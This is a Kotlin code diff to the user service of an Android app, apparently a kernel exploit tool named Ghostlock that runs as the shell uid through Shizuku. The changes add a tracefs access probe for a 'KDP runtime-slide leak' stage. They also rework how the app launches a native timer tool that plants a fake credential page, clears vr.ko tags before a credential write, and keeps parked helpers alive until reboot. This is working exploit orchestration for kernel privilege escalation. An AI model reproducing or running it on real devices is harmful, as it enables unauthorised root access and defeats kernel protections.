@@ -52,6 +52,63 @@ class GhostlockUserService(private val context: Context) : IGhostlockUserService
         const val TIMER_TIMEOUT_MS = 10L * 60 * 1000
     }
 
+    /**
+     * The KDP runtime-slide leak reads tracefs from this shell-uid service;
+     * the pre-flight calls this before starting a profile that carries
+     * `ghostlock.umh.slide_leak`. It exercises exactly the three accesses the
+     * native leak stage needs and restores the event/tracing state:
+     * `trace_pipe_raw` read, `events/kmem/rss_stat/trigger` enable/disable and
+     * `tracing_on` write. Returns "ok" or a one-line diagnostic.
+     */
+    override fun probeTracefs(): String {
+        if (Process.myUid() != Process.SHELL_UID) {
+            return "Shizuku UserService uid=${Process.myUid()}, expected ${Process.SHELL_UID}"
+        }
+        val root = "/sys/kernel/tracing"
+        val trigger = "$root/events/kmem/rss_stat/trigger"
+        val raw = "$root/per_cpu/cpu0/trace_pipe_raw"
+        fun err(what: String, error: ErrnoException): String =
+            "$what: errno=${error.errno} ${Os.strerror(error.errno)}"
+        fun writeFile(path: String, text: String): ErrnoException? {
+            return try {
+                val fd = Os.open(
+                    path,
+                    OsConstants.O_WRONLY or OsConstants.O_CLOEXEC,
+                    0,
+                )
+                try {
+                    val bytes = text.toByteArray(StandardCharsets.UTF_8)
+                    Os.write(fd, bytes, 0, bytes.size)
+                } finally {
+                    runCatching { Os.close(fd) }
+                }
+                null
+            } catch (error: ErrnoException) {
+                error
+            }
+        }
+        try {
+            val fd = Os.open(
+                raw,
+                OsConstants.O_RDONLY or OsConstants.O_NONBLOCK or
+                    OsConstants.O_CLOEXEC,
+                0,
+            )
+            runCatching { Os.close(fd) }
+        } catch (error: ErrnoException) {
+            return err("tracefs raw read denied", error)
+        }
+        writeFile(trigger, "enable_event:kmem:kmem_cache_alloc\n")?.let {
+            return err("tracefs trigger write denied", it)
+        }
+        /* Restore the event state; a disable failure is diagnostic only. */
+        runCatching { writeFile(trigger, "disable_event:kmem:kmem_cache_alloc\n") }
+        writeFile("$root/tracing_on", "0")?.let {
+            return err("tracefs tracing_on write denied", it)
+        }
+        return "ok"
+    }
+
     override fun runExploit(
         safeMode: Boolean,
         anchorTrusted: Boolean,
@@ -411,87 +468,164 @@ class GhostlockUserService(private val context: Context) : IGhostlockUserService
             handoffTargetsFile = targetsFile
         }
         val logFile = File(workDir, "timer-${System.currentTimeMillis()}.log")
-        val argv = mutableListOf(timer.absolutePath, "--profile", profileFile.absolutePath)
-        handoffTargetsFile?.let {
-            argv += "--handoff-targets"
-            argv += it.absolutePath
-        }
-        /* The same user choice the native backend gets: the timer applies the
-         * shared vr.ko tag-clear policy before its credential write. */
-        argv += "--vr-tag-clear"
-        argv += vrTagClear.ifBlank { "auto" }
-        argv += mode
-        callback.onLog("<b> starting timer: ${argv.joinToString(" ")}")
-        val process = ProcessBuilder(argv)
-            .directory(workDir)
-            .redirectErrorStream(true)
-            .redirectOutput(logFile)
-            .apply {
-                environment()["HOME"] = workDir.absolutePath
-                environment()["TMPDIR"] = workDir.absolutePath
-                /* Debug builds instrument the arm observer so a series needs
-                 * no marker file or environment step; release builds leave it
-                 * off.  The native prints one [obs] line per plant; see
-                 * docs/analysis/timer-arm-observer-histogram-rationale.md. */
-                if (BuildConfig.DEBUG) {
-                    environment()["TIMER_OBS_HIST"] = "1"
-                }
-                /* The timer's own handoff core calls sgpatch_load; stage the
-                 * per-KMI patches where this shell-uid process can read them
-                 * (plan §17). Absent assets leave the variable unset. */
-                SgpatchAssets.stage(context, File(workDir, "sgpatch"))?.let {
-                    environment()[SgpatchAssets.ENV_DIR] = it.absolutePath
-                    if (SgpatchAssets.forceMarkerExists(context)) {
-                        environment()[SgpatchAssets.ENV_FORCE] = "1"
+        try {
+            val argv = mutableListOf(timer.absolutePath, "--profile", profileFile.absolutePath)
+            handoffTargetsFile?.let {
+                argv += "--handoff-targets"
+                argv += it.absolutePath
+            }
+            /* The same user choice the native backend gets: the timer applies the
+             * shared vr.ko tag-clear policy before its credential write. */
+            argv += "--vr-tag-clear"
+            argv += vrTagClear.ifBlank { "auto" }
+            argv += "--verdict-stderr"
+            argv += mode
+            callback.onLog("<b> starting timer: ${argv.joinToString(" ")}")
+            val process = ProcessBuilder(argv)
+                .directory(workDir)
+                .redirectOutput(logFile)
+                .apply {
+                    environment()["HOME"] = workDir.absolutePath
+                    environment()["TMPDIR"] = workDir.absolutePath
+                    /* Debug builds instrument the arm observer so a series needs
+                     * no marker file or environment step; release builds leave it
+                     * off.  The native prints one [obs] line per plant; see
+                     * docs/analysis/timer-arm-observer-histogram-rationale.md. */
+                    if (BuildConfig.DEBUG) {
+                        environment()["TIMER_OBS_HIST"] = "1"
+                    }
+                    /* The timer's own handoff core calls sgpatch_load; stage the
+                     * per-KMI patches where this shell-uid process can read them
+                     * (plan §17). Absent assets leave the variable unset. */
+                    SgpatchAssets.stage(context, File(workDir, "sgpatch"))?.let {
+                        environment()[SgpatchAssets.ENV_DIR] = it.absolutePath
+                        if (SgpatchAssets.forceMarkerExists(context)) {
+                            environment()[SgpatchAssets.ENV_FORCE] = "1"
+                        }
                     }
                 }
+                .start()
+            val verdict = AtomicInteger(Int.MIN_VALUE)
+            val protocolError = AtomicBoolean(false)
+            val logOffset = java.util.concurrent.atomic.AtomicLong(0)
+            val tailer = Thread({
+                tailTimerLog(logFile, callback, logOffset)
+            }, "ghostlock-shizuku-timer-tailer").apply {
+                isDaemon = true
+                start()
             }
-            .start()
-        val verdict = AtomicInteger(Int.MIN_VALUE)
-        val logOffset = java.util.concurrent.atomic.AtomicLong(0)
-        val onLine: (String) -> Unit = { line ->
-            TimerVerdict.of(line)?.let { verdict.compareAndSet(Int.MIN_VALUE, it) }
-        }
-        val tailer = Thread({
-            tailTimerLog(logFile, callback, logOffset, onLine)
-        }, "ghostlock-shizuku-timer-tailer").apply {
-            isDaemon = true
-            start()
-        }
-        val deadline = System.currentTimeMillis() + TIMER_TIMEOUT_MS
-        while (System.currentTimeMillis() < deadline && verdict.get() == Int.MIN_VALUE) {
-            if (!process.isAlive) {
-                verdict.compareAndSet(Int.MIN_VALUE, process.exitValue())
-                break
+            val stderrReader = Thread({
+                readTimerStderr(process.errorStream, callback, verdict, protocolError)
+            }, "ghostlock-shizuku-timer-stderr").apply {
+                isDaemon = true
+                start()
             }
-            Thread.sleep(100)
+            val deadline = System.currentTimeMillis() + TIMER_TIMEOUT_MS
+            while (System.currentTimeMillis() < deadline &&
+                verdict.get() == Int.MIN_VALUE && !protocolError.get()
+            ) {
+                if (!process.isAlive) {
+                    stderrReader.join(500)
+                    verdict.compareAndSet(Int.MIN_VALUE, process.exitValue())
+                    break
+                }
+                Thread.sleep(100)
+            }
+            tailer.interrupt()
+            tailer.join(1000)
+            runCatching { process.errorStream.close() }
+            stderrReader.join(200)
+            /* The tool's last log lines can land after the tailer's final poll
+             * (a probe exits in ~100 ms); drain them before returning. */
+            if (!tailer.isAlive) drainTimerLog(logFile, callback, logOffset)
+            val outcome = verdict.get()
+            if (protocolError.get() && outcome == Int.MIN_VALUE) {
+                callback.onLog(
+                    "<s> error: timer verdict pipe was not understood; reboot before retrying",
+                )
+                return TimerVerdict.NoVerdict
+            }
+            if (outcome == Int.MIN_VALUE) {
+                callback.onLog("<s> error: timer produced no verdict in ${TIMER_TIMEOUT_MS / 1000}s")
+                return TimerVerdict.NoVerdict
+            }
+            /* A parked process is left running on purpose: it is what keeps the
+             * fake cred page (or the failed-plant zombies) alive until reboot.
+             * A hit's note must read as the expected end state, not a fault. */
+            val note = when (outcome) {
+                TimerVerdict.Success ->
+                    "success; the parked helper holds the fake cred page until reboot (expected)"
+                TimerVerdict.ParkedFailure ->
+                    "failed; the parked helper holds the failed plants until reboot"
+                TimerVerdict.TimingMiss ->
+                    "timing rendezvous missed; automatic tuning ran out"
+                TimerVerdict.LayoutLost -> "a CPU was paused; nothing was planted"
+                TimerVerdict.NoVerdict -> "no verdict; reboot before retrying"
+                TimerVerdict.NotStarted -> "not started; the boot is unchanged"
+                else -> "the tool exited; reboot before retrying"
+            }
+            callback.onLog("<b> timer verdict=$outcome ($note)")
+            return outcome
+        } finally {
+            runCatching { File(workDir, "timer-verdict.fifo").delete() }
         }
-        tailer.interrupt()
-        tailer.join(1000)
-        /* The tool's last lines can land after the tailer's final poll (a
-         * probe exits in ~100 ms); drain them before reading the verdict so
-         * the log and the marker are never lost. */
-        if (!tailer.isAlive) drainTimerLog(logFile, callback, logOffset, onLine)
-        val outcome = verdict.get()
-        if (outcome == Int.MIN_VALUE) {
-            callback.onLog("<s> error: timer produced no verdict in ${TIMER_TIMEOUT_MS / 1000}s")
-            return TimerVerdict.NoVerdict
+    }
+
+    /** Reads the tool's stderr: one verdict record, other lines passed through. */
+    private fun readTimerStderr(
+        stream: java.io.InputStream,
+        callback: IGhostlockCallback,
+        verdict: AtomicInteger,
+        protocolError: AtomicBoolean,
+    ) {
+        runCatching {
+            stream.use { input ->
+                val buf = ByteArray(512)
+                val pending = StringBuilder()
+                while (true) {
+                    val n = input.read(buf)
+                    if (n < 0) break
+                    if (n == 0) continue
+                    pending.append(String(buf, 0, n, StandardCharsets.UTF_8))
+                    while (true) {
+                        val nl = pending.indexOf("\n")
+                        if (nl < 0) break
+                        val line = pending.substring(0, nl)
+                        pending.delete(0, nl + 1)
+                        if (consumeTimerStderr(line, callback, verdict, protocolError)) return
+                    }
+                }
+                if (pending.isNotEmpty()) {
+                    consumeTimerStderr(pending.toString(), callback, verdict, protocolError)
+                }
+            }
         }
-        /* A parked process is left running on purpose: it is what keeps the
-         * fake cred page (or the failed-plant zombies) alive until reboot.
-         * A hit's note must read as the expected end state, not a fault. */
-        val note = when (outcome) {
-            TimerVerdict.Success ->
-                "success; the parked helper holds the fake cred page until reboot (expected)"
-            TimerVerdict.ParkedFailure ->
-                "failed; the parked helper holds the failed plants until reboot"
-            TimerVerdict.LayoutLost -> "a CPU was paused; nothing was planted"
-            TimerVerdict.NoVerdict -> "no verdict; reboot before retrying"
-            TimerVerdict.NotStarted -> "not started; the boot is unchanged"
-            else -> "the tool exited; reboot before retrying"
+    }
+
+    private fun consumeTimerStderr(
+        line: String,
+        callback: IGhostlockCallback,
+        verdict: AtomicInteger,
+        protocolError: AtomicBoolean,
+    ): Boolean {
+        val code = TimerVerdict.parseRecord(line)
+        if (code != null) {
+            verdict.compareAndSet(Int.MIN_VALUE, code)
+            return true
         }
-        callback.onLog("<b> timer verdict=$outcome ($note)")
-        return outcome
+        if (line.startsWith(TimerVerdict.RecordMagic)) {
+            synchronized(callback) {
+                runCatching {
+                    callback.onLog("<s> error: unrecognized timer verdict record: $line")
+                }
+            }
+            protocolError.set(true)
+            return true
+        }
+        if (line.isNotEmpty()) {
+            synchronized(callback) { runCatching { callback.onLog(line) } }
+        }
+        return false
     }
 
     /** Forwards the growing timer log file; the tool is never backpressured. */
@@ -499,12 +633,10 @@ class GhostlockUserService(private val context: Context) : IGhostlockUserService
         logFile: File,
         callback: IGhostlockCallback,
         offset: java.util.concurrent.atomic.AtomicLong,
-        onLine: (String) -> Unit,
     ) {
         while (!Thread.currentThread().isInterrupted) {
             TimerLogTail.read(logFile, offset, includeTrailingPartial = false) { line ->
-                onLine(line)
-                runCatching { callback.onLog(line) }
+                synchronized(callback) { runCatching { callback.onLog(line) } }
             }
             try {
                 Thread.sleep(100)
@@ -520,11 +652,9 @@ class GhostlockUserService(private val context: Context) : IGhostlockUserService
         logFile: File,
         callback: IGhostlockCallback,
         offset: java.util.concurrent.atomic.AtomicLong,
-        onLine: (String) -> Unit,
     ) {
         TimerLogTail.read(logFile, offset, includeTrailingPartial = true) { line ->
-            onLine(line)
-            runCatching { callback.onLog(line) }
+            synchronized(callback) { runCatching { callback.onLog(line) } }
         }
     }
 
